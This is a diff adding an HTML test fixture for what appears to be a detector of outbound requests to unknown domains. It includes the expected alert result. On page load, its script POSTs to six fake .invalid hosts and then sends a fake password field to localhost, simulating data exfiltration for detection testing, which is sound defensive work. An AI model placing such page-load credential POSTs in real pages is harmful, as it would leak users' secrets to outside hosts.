@@ -1,0 +1,20 @@
+<!-- Expected result: 1 High (the sensitive POST) + 1 Medium summary event, score 65; all values hardcoded and fake. -->
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Aggregate Unknown Domains Test</title>
+  <script>
+    fetch('http://host1.invalid/a', { method: 'POST', body: 'hello=world' }).catch(() => {});
+    fetch('http://host2.invalid/a', { method: 'POST', body: 'hello=world' }).catch(() => {});
+    fetch('http://host3.invalid/a', { method: 'POST', body: 'hello=world' }).catch(() => {});
+    fetch('http://host4.invalid/a', { method: 'POST', body: 'hello=world' }).catch(() => {});
+    fetch('http://host5.invalid/a', { method: 'POST', body: 'hello=world' }).catch(() => {});
+    fetch('http://host6.invalid/a', { method: 'POST', body: 'hello=world' }).catch(() => {});
+    fetch('http://localhost:9999/x', { method: 'POST', body: 'password=FAKE-DEMO-123' }).catch(() => {});
+  </script>
+</head>
+<body>
+  <pre id="out">This page sends six harmless POSTs to distinct fake hosts, then one sensitive POST with a hardcoded fake value.</pre>
+</body>
+</html>
